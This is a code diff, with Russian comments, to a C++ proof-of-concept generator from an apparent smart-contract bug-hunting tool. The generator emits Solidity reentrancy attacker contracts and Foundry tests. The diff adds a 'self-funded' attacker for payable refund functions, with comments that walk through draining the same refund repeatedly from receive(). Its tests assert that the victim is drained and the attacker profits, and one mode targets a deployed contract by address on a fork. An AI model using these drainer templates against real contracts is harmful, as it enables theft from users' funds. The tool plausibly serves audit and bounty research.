@@ -44,6 +44,56 @@ std::string argListAC(const std::vector<std::string>& types) {
     }
     return s;
 }
+
+// находка, которую атакующий финансирует вызовом самой уязвимой функции
+bool selfFunded(const Finding& f) { return f.vulnPayable && f.fundingFunction.empty(); }
+
+// атакующий для payable-функции с возвратом средств прежнему участнику (аукцион):
+// 1) первым вызовом становится получателем возврата; 2) вторым вызовом запускает
+// возврат; 3) в callback вызывает функцию снова — состояние ещё старое, и та же
+// сумма возвращается повторно. каждый повторный взнос — половина полученного,
+// поэтому каждый уровень вложенности приносит вторую половину. MAX_DEPTH держит
+// стек вызовов в пределах EVM; условие на баланс не даёт упасть на пустой жертве
+void emitSelfFundedAttacker(std::ostringstream& os, const std::string& contract,
+                            const std::string& targetType, const Finding& f) {
+    const std::string args = argList(f.vulnParamTypes);
+    const std::string call = "target." + f.function;
+    os << "// атакующий: уязвимая функция сама принимает ETH и возвращает взнос прежнему\n";
+    os << "// участнику до обновления состояния. повторный вход — из receive()\n";
+    os << "contract " << contract << "Attacker {\n";
+    os << "    " << targetType << " public target;\n";
+    os << "    uint256 public constant STEP = 1 ether;\n";
+    os << "    uint256 public constant MAX_DEPTH = 64;\n";
+    os << "    uint256 public depth;\n\n";
+    os << "    constructor(" << targetType << " _target) {\n";
+    os << "        target = _target;\n";
+    os << "    }\n\n";
+    os << "    function attack() external payable {\n";
+    os << "        uint256 stake = (msg.value * 2) / 3;\n";
+    os << "        " << call << "{value: stake}(" << args << ");               // становимся получателем\n";
+    os << "        " << call << "{value: msg.value - stake}(" << args << ");   // запускаем возврат\n";
+    os << "    }\n\n";
+    os << "    receive() external payable {\n";
+    os << "        if (depth < MAX_DEPTH && address(target).balance >= msg.value) {\n";
+    os << "            ++depth;\n";
+    os << "            " << call << "{value: msg.value / 2}(" << args << ");\n";
+    os << "        }\n";
+    os << "    }\n";
+    os << "}\n\n";
+}
+
+// проверки теста для самофинансируемой атаки: жертва потеряла, атакующий получил
+// больше вложенного (STAKE), а не просто «что-то»
+void emitSelfFundedAsserts(std::ostringstream& os) {
+    os << "        uint256 victimBefore = address(victim).balance;\n";
+    os << "        attacker.attack{value: STAKE}();\n";
+    os << "        emit log_named_decimal_uint(\"victim before\", victimBefore, 18);\n";
+    os << "        emit log_named_decimal_uint(\"victim after\", address(victim).balance, 18);\n";
+    os << "        emit log_named_decimal_uint(\"attacker after\", address(attacker).balance, 18);\n";
+    os << "        emit log_named_uint(\"reentrancy depth\", attacker.depth());\n";
+    os << "        assertLt(address(victim).balance,   victimBefore, \"victim not drained\");\n";
+    os << "        assertGt(address(attacker).balance, STAKE,        \"attacker did not profit\");\n";
+}
 }  // namespace
 
 std::string PocGenerator::generateReentrancy(const std::string& contract, const Finding& f,
@@ -67,26 +117,31 @@ std::string PocGenerator::generateReentrancy(const std::string& contract, const 
         os << "import \"forge-std/Test.sol\";\n\n";
         // интерфейс жертвы из сигнатур (исходник развёрнутого контракта не нужен)
         os << "interface " << I << " {\n";
-        os << "    function " << fn << "(" << ifaceParams(f.vulnParamTypes) << ") external;\n";
+        os << "    function " << fn << "(" << ifaceParams(f.vulnParamTypes) << ") external"
+           << (f.vulnPayable ? " payable" : "") << ";\n";
         if (!f.fundingFunction.empty())
             os << "    function " << f.fundingFunction << "("
                << ifaceParams(f.fundingParamTypes) << ") external payable;\n";
         os << "}\n\n";
-        // атакующий (реентрантный callback)
-        os << "contract " << contract << "Attacker {\n";
-        os << "    " << I << " public target;\n";
-        os << "    uint256 public constant STEP = 1 ether;\n";
-        os << "    constructor(" << I << " _t) { target = _t; }\n";
-        os << "    function attack() external payable {\n";
-        if (!f.fundingFunction.empty())
-            os << "        target." << f.fundingFunction << "{value: msg.value}("
-               << argList(f.fundingParamTypes) << ");\n";
-        os << "        " << vc << ";\n";
-        os << "    }\n";
-        os << "    receive() external payable {\n";
-        os << "        if (address(target).balance >= STEP) " << vc << ";\n";
-        os << "    }\n";
-        os << "}\n\n";
+        if (selfFunded(f)) {
+            emitSelfFundedAttacker(os, contract, I, f);
+        } else {
+            // атакующий (реентрантный callback)
+            os << "contract " << contract << "Attacker {\n";
+            os << "    " << I << " public target;\n";
+            os << "    uint256 public constant STEP = 1 ether;\n";
+            os << "    constructor(" << I << " _t) { target = _t; }\n";
+            os << "    function attack() external payable {\n";
+            if (!f.fundingFunction.empty())
+                os << "        target." << f.fundingFunction << "{value: msg.value}("
+                   << argList(f.fundingParamTypes) << ");\n";
+            os << "        " << vc << ";\n";
+            os << "    }\n";
+            os << "    receive() external payable {\n";
+            os << "        if (address(target).balance >= STEP) " << vc << ";\n";
+            os << "    }\n";
+            os << "}\n\n";
+        }
         // тест: форк + вызов по адресу
         os << "contract " << contract << "ReentrancyForkTest is Test {\n";
         os << "    " << I << " victim;\n";
@@ -98,13 +153,20 @@ std::string PocGenerator::generateReentrancy(const std::string& contract, const 
         os << "        victim = " << I << "(VICTIM);\n";
         os << "        attacker = new " << contract << "Attacker(victim);\n";
         os << "    }\n";
-        os << "    function test_ReentrancyDrainsVictim() public {\n";
-        os << "        uint256 victimBefore   = address(victim).balance;\n";
-        os << "        uint256 attackerBefore = address(attacker).balance;\n";
-        os << "        attacker.attack{value: 1 ether}();\n";
-        os << "        assertLt(address(victim).balance,   victimBefore,   \"victim not drained\");\n";
-        os << "        assertGt(address(attacker).balance, attackerBefore, \"attacker did not profit\");\n";
-        os << "    }\n";
+        if (selfFunded(f)) {
+            os << "    uint256 constant STAKE = 1 ether;\n";
+            os << "    function test_ReentrancyDrainsVictim() public {\n";
+            emitSelfFundedAsserts(os);
+            os << "    }\n";
+        } else {
+            os << "    function test_ReentrancyDrainsVictim() public {\n";
+            os << "        uint256 victimBefore   = address(victim).balance;\n";
+            os << "        uint256 attackerBefore = address(attacker).balance;\n";
+            os << "        attacker.attack{value: 1 ether}();\n";
+            os << "        assertLt(address(victim).balance,   victimBefore,   \"victim not drained\");\n";
+            os << "        assertGt(address(attacker).balance, attackerBefore, \"attacker did not profit\");\n";
+            os << "    }\n";
+        }
         os << "}\n";
         return os.str();
     }
@@ -147,34 +209,39 @@ std::string PocGenerator::generateReentrancy(const std::string& contract, const 
     os << "import \"forge-std/Test.sol\";\n";
     os << "import {" << contract << "} from \"../src/" << contract << ".sol\";\n\n";
 
-    // --- атакующий контракт ---
-    os << "// атакующий: реентрантно вызывает уязвимую функцию из callback,\n";
-    os << "// пока у жертвы остаются средства\n";
-    os << "contract " << contract << "Attacker {\n";
-    os << "    " << contract << " public target;\n";
-    os << "    uint256 public constant STEP = 1 ether;\n\n";
-    os << "    constructor(" << contract << " _target) {\n";
-    os << "        target = _target;\n";
-    os << "    }\n\n";
-    os << "    // точка входа атаки\n";
-    os << "    function attack() external payable {\n";
-    if (!f.fundingFunction.empty()) {
-        // детектор нашёл функцию-депозит (пополняет тот же слот через msg.value)
-        os << "        // депозит перед атакой (найден статически)\n";
-        os << "        target." << f.fundingFunction << "{value: msg.value}("
-           << argList(f.fundingParamTypes) << ");\n";
+    if (selfFunded(f)) {
+        emitSelfFundedAttacker(os, contract, contract, f);
     } else {
-        os << "        // TODO(hunter): если нужен предварительный депозит — вызвать его здесь\n";
+        // --- атакующий контракт ---
+        os << "// атакующий: реентрантно вызывает уязвимую функцию из callback,\n";
+        os << "// пока у жертвы остаются средства\n";
+        os << "contract " << contract << "Attacker {\n";
+        os << "    " << contract << " public target;\n";
+        os << "    uint256 public constant STEP = 1 ether;\n\n";
+        os << "    constructor(" << contract << " _target) {\n";
+        os << "        target = _target;\n";
+        os << "    }\n\n";
+        os << "    // точка входа атаки\n";
+        os << "    function attack() external payable {\n";
+        if (!f.fundingFunction.empty()) {
+            // детектор нашёл функцию-депозит (пополняет тот же слот через msg.value)
+            os << "        // депозит перед атакой (найден статически)\n";
+            os << "        target." << f.fundingFunction << "{value: msg.value}("
+               << argList(f.fundingParamTypes) << ");\n";
+        } else {
+            os << "        // TODO(hunter): если нужен предварительный депозит — вызвать его здесь\n";
+        }
+        os << "        " << vulnCall << ";\n";
+        os << "    }\n\n";
+        os << "    // реентрантный callback: пока жертва платит — заходим снова\n";
+        os << "    receive() external payable {\n";
+        os << "        if (address(target).balance >= STEP) {\n";
+        os << "            " << vulnCall << ";\n";
+        os << "        }\n";
+        os << "    }\n";
+        os << "}\n\n";
+
     }
-    os << "        " << vulnCall << ";\n";
-    os << "    }\n\n";
-    os << "    // реентрантный callback: пока жертва платит — заходим снова\n";
-    os << "    receive() external payable {\n";
-    os << "        if (address(target).balance >= STEP) {\n";
-    os << "            " << vulnCall << ";\n";
-    os << "        }\n";
-    os << "    }\n";
-    os << "}\n\n";
 
     // --- Foundry-тест, доказывающий кражу ---
     os << "contract " << contract << "ReentrancyTest is Test {\n";
@@ -187,14 +254,21 @@ std::string PocGenerator::generateReentrancy(const std::string& contract, const 
     os << "        vm.deal(address(victim), 10 ether);   // наполняем жертву\n";
     os << "        attacker = new " << contract << "Attacker(victim);\n";
     os << "    }\n\n";
-    os << "    function test_ReentrancyDrainsVictim() public {\n";
-    os << "        uint256 victimBefore   = address(victim).balance;\n";
-    os << "        uint256 attackerBefore = address(attacker).balance;\n\n";
-    os << "        attacker.attack{value: 1 ether}();\n\n";
-    os << "        // доказательство эксплойта: баланс жертвы упал, атакующего — вырос\n";
-    os << "        assertLt(address(victim).balance,   victimBefore,   \"victim not drained\");\n";
-    os << "        assertGt(address(attacker).balance, attackerBefore, \"attacker did not profit\");\n";
-    os << "    }\n";
+    if (selfFunded(f)) {
+        os << "    uint256 constant STAKE = 1 ether;\n\n";
+        os << "    function test_ReentrancyDrainsVictim() public {\n";
+        emitSelfFundedAsserts(os);
+        os << "    }\n";
+    } else {
+        os << "    function test_ReentrancyDrainsVictim() public {\n";
+        os << "        uint256 victimBefore   = address(victim).balance;\n";
+        os << "        uint256 attackerBefore = address(attacker).balance;\n\n";
+        os << "        attacker.attack{value: 1 ether}();\n\n";
+        os << "        // доказательство эксплойта: баланс жертвы упал, атакующего — вырос\n";
+        os << "        assertLt(address(victim).balance,   victimBefore,   \"victim not drained\");\n";
+        os << "        assertGt(address(attacker).balance, attackerBefore, \"attacker did not profit\");\n";
+        os << "    }\n";
+    }
     os << "}\n";
 
     return os.str();
